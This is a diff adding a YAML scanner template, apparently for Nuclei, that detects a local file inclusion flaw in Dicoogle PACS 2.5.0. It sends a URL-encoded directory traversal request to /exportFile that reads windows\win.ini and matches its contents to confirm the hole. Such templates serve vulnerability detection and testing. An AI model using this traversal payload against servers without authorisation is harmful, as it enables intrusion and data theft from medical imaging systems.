@@ -1,0 +1,23 @@
+id: dicoogle-pacs-lfi
+info:
+  name: Dicoogle PACS 2.5.0 - Local File Inclusion
+  severity: high
+  tags:
+  - edb
+  - windows
+  - lfi
+  - dicoogle
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/exportFile?UID=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
